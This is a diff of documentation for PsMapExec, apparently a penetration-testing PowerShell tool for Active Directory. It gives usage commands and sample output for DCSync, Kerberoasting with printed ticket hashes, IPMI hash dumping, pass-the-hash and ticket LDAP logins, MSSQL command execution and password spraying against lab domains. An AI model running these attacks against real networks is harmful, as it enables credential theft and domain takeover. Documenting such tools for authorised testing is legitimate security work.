@@ -1,15 +1,18 @@
 ## Introduction
 
+In the context of PsMapExec, methods refer to the various built-in functions that enable interaction with systems over specific protocols. Each method defines how PsMapExec performs a task — for instance, the SMB and WMI methods facilitate access checks and remote code execution using their respective protocols. The Spray method tells PsMapExec to conduct a credential spraying operation with the supplied arguments, while the LDAP method directs it to connect to a target LDAP server. PsMapExec supports a range of methods, each tailored for different types of operations. Refer to the table of contents below for details on how to use each one effectively.
+
 ## Contents
 
 ### 🔗 Table of Contents
 
 - [Command Execution](#command-execution)  
 - [DCSync](#dcsync)  
-- [Inject](#inject)  
 - [GenRelayList / SMB Signing](#genrelaylist--smb-signing)  
+- [Inject](#inject)  
 - [IPMI](#ipmi)  
 - [Kerberoast](#kerberoast)  
+- [LDAP / LDAPS](#ldap--ldaps)  
 - [MSSQL](#mssql)  
 - [Session Hunter](#session-hunter)  
 - [Spray](#spray)
@@ -93,6 +96,10 @@ Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fd
 
 Performs DCSync against specified Domain Controller(s). Output is stored in `$pwd\PME\DCSync\DCSync_Full_Dump` unless a specific user is targeted in which case data is stored in `$pwd\PME\DCSync\DCSync_User_Dump`
 
+**Primary Purpose:** Remote DCSyncing and domain password analysis.
+
+## Usage
+
 ```powershell
 # Target a specific DC
 PsMapExec dcsync -Targets DC01.security.local -ShowOutput
@@ -157,6 +164,43 @@ Credentials:
 
 &nbsp;
 
+# GenRelayList / SMB Signing
+
+PsMapExec supports SMB signing checks to determine which specified targets have signing enabled.
+
+Output for systems which do not require SMB signing will be stored in `$pwd\PME\SMB\SigningNotRequired.txt`
+
+**Primary Purpose:** Identification of systems for SMB signing status.
+
+## Usage
+
+```powershell
+PsMapExec GenRelayList -Targets All
+```
+
+By default, the results are parsed and a list of hostnames are written to disk in the PME folder for all hosts which do not require signing.
+
+
+### Example Output
+```
+PS > PsMapExec GenRelayList -Targets All -Domain Security.local
+
+GenRelayList   10.10.10.111    DC02.security.local           Windows Server 2019 Standard      [-] SMB Signing Required
+GenRelayList   10.10.10.100    DC01.security.local           Windows Server 2022 Standard      [-] SMB Signing Required
+GenRelayList   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [+] SMB Signing not Required
+GenRelayList   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SMB Signing not Required
+GenRelayList   10.10.10.5      SRV2012.security.local        Windows Server 2012 R2 Standard   [+] SMB Signing not Required
+GenRelayList   10.10.10.17     MSSQL01.security.local        Windows Server 2022 Standard      [-] SMB Signing Required
+
+Success Count    : 3
+Script Completed : 08:18:34
+Elapsed Time     : 00:00:01.2651776
+```
+
+&nbsp;
+
+&nbsp;
+
 # Inject
 
 A simple method, Inject is used to inject a kerberos ticket in memory. There are two primary reasons for performing this method:
@@ -164,6 +208,11 @@ A simple method, Inject is used to inject a kerberos ticket in memory. There are
 
 * You do not have any kerberos tickets already in memory, for example when working from a non-domain joined system
 * You wish to revert to different "credentials" after performing impersonation in PsMapExec
+
+
+**Primary Purpose:** Changing current user context with various credential material (Rubeus ptt)
+
+## Usage
 
 ### Ticket
 
@@ -241,68 +290,18 @@ Current LogonId is 0:0xb7ed6
 
 &nbsp;
 
-
-# GenRelayList / SMB Signing
-
-PsMapExec supports SMB signing checks to determine which specified targets have signing enabled.
-
-Output for systems which do not require SMB signing will be stored in `$pwd\PME\SMB\SigningNotRequired.txt`
-
-### Optional Parameters
-
-| Parameter     | Value  | Description                                      |
-|--------------|--------|--------------------------------------------------|
-| `-Domain`     | Domain | Set the Domain for which to run against         |
-| `-SuccessOnly`| N/A    | Only shows results where SMB signing is not required |
-
-
-### Usage
-
-```powershell
-PsMapExec GenRelayList -Targets All
-```
-
-By default, the results are parsed and a list of hostnames are written to disk in the PME folder for all hosts which do not require signing.
-
-### Example Output
-```
-PS > PsMapExec GenRelayList -Targets All -Domain Security.local
-
-GenRelayList   10.10.10.111    DC02.security.local           Windows Server 2019 Standard      [-] SMB Signing Required
-GenRelayList   10.10.10.100    DC01.security.local           Windows Server 2022 Standard      [-] SMB Signing Required
-GenRelayList   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [+] SMB Signing not Required
-GenRelayList   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SMB Signing not Required
-GenRelayList   10.10.10.5      SRV2012.security.local        Windows Server 2012 R2 Standard   [+] SMB Signing not Required
-GenRelayList   10.10.10.17     MSSQL01.security.local        Windows Server 2022 Standard      [-] SMB Signing Required
-
-Success Count    : 3
-Script Completed : 08:18:34
-Elapsed Time     : 00:00:01.2651776
-```
-
-&nbsp;
-
-&nbsp;
-
 # IPMI
 
 This method will attempt to dump hashes for vulnerable IPMI servers. By default, a built in user list is used unless otherwise specified in which case a user list can be queried from the domain or a single username can be tried against the IPMI server.
 
 Successful hash output is written to `$PWD\PME\IPMI`
 
+**Primary Purpose:** IPMI hash dumping.
+
+## Usage
 
 
-### Optional Parameters
-
-| Parameter      | Value           | Description                                              |
-|----------------|----------------|----------------------------------------------------------|
-| `-Domain`      | Domain          | Target domain to grab targets or a user list from        |
-| `-SuccessOnly` | N/A             | Shows only successful attempts to console                |
-| `-Option`      | IPMI:DomainUsers| Uses domain users as a user list against IPMI targets    |
-| `-Option`      | IPMI:admin      | Specify a single username to try against IPMI targets    |
-
-
-Standard targeting user the built in user list
+Standard targeting using the built in user list
 
 ```powershell
 PsMapExec IPMI -Targets [Targets]
@@ -314,6 +313,10 @@ Using a list of domain users as a user list, targeting all domain joined systems
 ```powershell
 PsMapExec IPMI -Targets All -Option IPMI:DomainUsers
 ```
+Using a single username for authentication
+```
+PsMapExec IPMI -Targets All -Option IPMI:admin
+```
 
 
 &nbsp;
@@ -322,7 +325,9 @@ PsMapExec IPMI -Targets All -Option IPMI:DomainUsers
 
 # Kerberoast
 
-PsMapExec will now perform kerberoasting. By default, all kerberoastable users are obtained and written to file. All hashes are output to file and split into each file depending on the associated encryption.
+This method will connect targeted domain and perform kerberoasting on eligible accounts. This method also supprots targeted, single user roasting where required. Depending on the encryption type retrieved, PsMapExec will store collected hashes in two seperate files in a hashcat format ready for password cracking.
+
+**Primary Purpose:** Kerberoasting
 
 Output is stored in: `$PWD\PME\Kerberoast`
 
@@ -339,29 +344,105 @@ Output is stored in: `$PWD\PME\Kerberoast`
 Obtain all Kerberoastable users from target domain
 
 ```powershell
-PsMapExec kerberoast -Domain north.sevenkingdoms.local
+PsMapExec kerberoast -Domain dev.security.local -ShowOutput
 ```
+### Example Output 
+```
+PS > PsMapExec kerberoast -Domain dev.security.local -ShowOutput
 
+[*] Found 2 roastable Users
+
+User          : dev_user_1
+SPN           : cifs/aLDM2NE6T7j58xUl.domain.com
+
+$krb5tgs$23$*dev_user_1$dev.security.local$cifs/aLDM2NE6T7j58xUl.domain.com*$8CDDB07653F3D27A24395D00220D0798$5AE09881A4
+DFE935E11F3A26D5C8A49766D135965B40DEE6525D8E6186058B70505096A94C05581218B739ACF05DD89A27DF7C9885E7255863CE6C4349D2FDD3FF
+EE167259FF905A8292B30C12904BE9DB07E3E43192662A141010E02CD4A5468C957E7C60617D8CD7B33059718E7204F2186504EB3D604AF95A613E80
+
+< -- Snip -->
+
+User          : dev_user_2
+SPN           : cifs/9Dl1TKMroOy2EtLN.domain.com
+
+$krb5tgs$23$*dev_user_2$dev.security.local$cifs/9Dl1TKMroOy2EtLN.domain.com*$265787A4D7A2BBCF9D56D378501C5458$515A080C96
+3FCCCBE5DC5F5DAEB9A92BE35E55BFF9DFE9F594C5DF2053350A393E7D2FCA3A3F1AADBBCB0A9A0B10C2C15ABAD9A3BE55FD7E128C2E6B5E883ED9C9
+5CF0D68B4E2C24D84DCF61117E80611E3D85FBD63B95E013EEF03F8D4220E28A3497613AE4ABFC81AB5BEF6BD42E18DC4295BA37B231DCAC2989BD6F
+
+< -- Snip -->
+```
 
 Single user specification
 
 ```powershell
-PsMapExec Kerberoast -Option Kerberoast:USER
+PsMapExec Kerberoast -Option "Kerberoast:USER" -ShowOutput
+```
+### Example Output
+```
+PS > PsMapExec kerberoast -Domain dev.security.local -Option "Kerberoast:dev_user_1" -ShowOutput
+
+[*] Found 1 roastable Users
+
+User          : dev_user_1
+SPN           : cifs/aLDM2NE6T7j58xUl.domain.com
+
+$krb5tgs$23$*dev_user_1$dev.security.local$cifs/aLDM2NE6T7j58xUl.domain.com*$8CDDB07653F3D27A24395D00220D0798$5AE09881A4
+DFE935E11F3A26D5C8A49766D135965B40DEE6525D8E6186058B70505096A94C05581218B739ACF05DD89A27DF7C9885E7255863CE6C4349D2FDD3FF
+8E405CEFCB72F37A4B3BCF5070F651A9E0F036EFC90C710082F655B826C69DAD6B6CD03E9CE580799162A13DE60346A3158241225705F9C34B7158F4
+
+< -- Snip -->
 ```
 
+&nbsp;
 
-# MSSQL
+&nbsp;
 
-
-
-<div style="border:1px solid orange; padding:10px; background-color:#fff3cd; color:#856404; border-radius:4px;">
-<strong>Note:</strong> This method is currently under going a rework.</div>
+# LDAP / LDAPS
 
 
 ### **Description**
 
+This method is used for performing authentication to LDAP servers. Refer to the Modules page for in depth usage on what can be executed on LDAP servers.
 
-PsMapExec has incorporated support for the MSSQL method, representing a recent addition to its feature set. It is important to acknowledge that this functionality is still in its early stages and may exhibit occasional bugs and inaccuracies. Upcoming revisions are aimed at refining the MSSQL method, with a focus on introducing modules for tasks such as credential retrieval from databases, privilege escalation, and various other attack vectors.
+**Primary Purpose:** Authentication and LDAP based abuse vectors.
+
+## Usage
+
+**Note:** Use "LDAP" for the mthod name when uncencrypted LDAP connections to port 389 are required. Otherwise it is recommended to use "LDAPS" to connect to port 636 for encrypted communications.
+
+Simply check current user authentication to LDAP
+```powershell
+# Check authentication with current user credentials
+PsMapExec LDAP -Targets DC01
+
+# Execute modules as current user
+PsMapExec LDAP -Targets DC01 -Module [Module]
+
+# Check authentication with alternate credentials
+PsMapExec LDAP -Targets DC01 -Username Moe -Password Password123
+
+# Check authentication with alternate hash
+PsMapExec LDAP -Targets DC01 -Username Moe -Hash 602F5C34346BC946F9AC2C0922CD9EF6
+
+# Check authentication with alternate credentials (ticket) against all Domain Controllers over LDAPS
+PsMapExec LDAPS -Targets DCs -Ticket doIF+DCCBfSgAwIBBaEDA...
+```
+
+
+
+&nbsp;
+
+&nbsp;
+
+# MSSQL
+
+
+### **Description**
+
+The MSSQL method will identify MSSQL servers within the targeted domain and attempt to authenticate to each instance, either as the current user context or with provided local authentication credentials. Command execution is supported.
+
+**Primary Purpose:** Command execution and access checking on MSSQL servers.
+
+## Usage
 
 ### Authentication Types
 
@@ -370,9 +451,6 @@ The MSSQL module supports the following authentication types
 ```powershell
 # Current user
 PsMapExec MSSQL -Targets All
-
-# With Username and Password (Domain authentication)
-PsMapExec MSSQL -Targets All -Username [Username] -Password [Password]
 
 # Local Authentication (Authenticates through SQL Server login)
 PsMapExec MSSQL -Targets All -Username SA -Password Password123 -LocalAuth
@@ -403,23 +481,15 @@ PsMapExec MSSQL -Targets All -Command "whoami"
 
 # Session Hunter
 
-PsMapExec supports Leo4j's [Invoke-SessionHunter](https://github.com/Leo4j/Invoke-SessionHunter). The SessionHunter method identifies systems with privileged or administrative user sessions, checks whether the current or provided user credentials have administrative access, and, if so, continues with command execution.&#x20;
+PsMapExec supports Leo4j's [Invoke-SessionHunter](https://github.com/Leo4j/Invoke-SessionHunter). The SessionHunter method identifies systems with privileged or administrative user sessions, checks whether the current or provided user credentials have administrative access, and, if so, continues with command execution.
 
 This is an ideal method through which to filter target acquisition to isolate only the most pertinent targets.
 
-### Optional Parameters
 
-| Parameter      | Value       | Description                                                   |
-|----------------|-------------|---------------------------------------------------------------|
-| `-SuccessOnly` | N/A         | Only shows targets successful and relevant results           |
-| `-Domain`      | [Domain]    | Set the Domain for which to run against                      |
-| `-Command`     | [Command]   | Will execute commands over WMI on candidate systems          |
-| `-Module`      | [Module]    | Will execute specified modules over WMI on candidate systems |
-
-&nbsp;
+**Primary Purpose:** Command execution on systems that are likely to contain sensitive account credentials
 
 
-### Usage
+## Usage
 
 ```powershell
 # Without command execution (Check Access)
@@ -433,6 +503,7 @@ PsMapExec SessionHunter -Targets [Targets] -Module [Module]
 ```
 
 
+
 &nbsp;
 
 &nbsp;
@@ -440,7 +511,9 @@ PsMapExec SessionHunter -Targets [Targets] -Module [Module]
 
 # Spray
 
-The spray module offers various credential spraying techniques. PsMapExec is designed to respect the domain's default account lockout threshold, helping to prevent user lockouts. However, it does **not** account for fine-grained password policies (FGPPs). It’s recommended to verify whether FGPPs are in use within the environment, as they could lead to unintended account lockouts during spraying.
+The spray method offers various credential spraying techniques. PsMapExec is designed to respect the domain's default account lockout threshold, helping to prevent user lockouts. However, it does **not** account for fine-grained password policies (FGPPs). It’s recommended to verify whether FGPPs are in use within the environment, as they could lead to unintended account lockouts during spraying.
+
+**Primary Purpose:** Account validation through credential spraying
 
 
 ## Usage
@@ -508,7 +581,7 @@ PsMapExec Spray -SprayPassword [Password] -SuccessOnly
 ### Example Output
 
 ```
-PS > pme spray -domain security.local -SprayPassword Password123
+PS > PsMapExec spray -domain security.local -SprayPassword Password123
 
  - Lockout Threshold  : 20
  - Safety Limit value : 18
@@ -536,4 +609,3 @@ PS > pme spray -domain security.local -SprayPassword Password123
 
 [*] Output written to C:\Users\moe\PME\Spraying
 ```
-
